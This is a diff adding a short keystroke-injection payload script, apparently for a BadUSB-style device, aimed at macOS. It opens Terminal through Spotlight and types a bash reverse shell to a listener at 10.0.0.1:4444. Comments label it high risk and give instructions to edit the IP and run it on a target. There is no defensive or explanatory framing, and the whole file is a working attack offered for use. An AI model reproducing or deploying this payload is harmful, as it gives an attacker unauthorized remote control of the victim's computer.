@@ -1,0 +1,12 @@
+REM TITLE: Bash reverse shell to 10.0.0.1:4444 from Terminal (start a listener first; edit IP and port)
+REM OS: macOS
+REM RISK: high - opens a remote shell
+REM REQUIRES: macOS Terminal, listener at 10.0.0.1:4444 (edit)
+REM USAGE: arm + run on the target; edit IP/port and start the listener first
+DELAY 600
+GUI SPACE
+DELAY 900
+STRING terminal
+ENTER
+DELAY 1600
+STRINGLN bash -i >& /dev/tcp/10.0.0.1/4444 0>&1
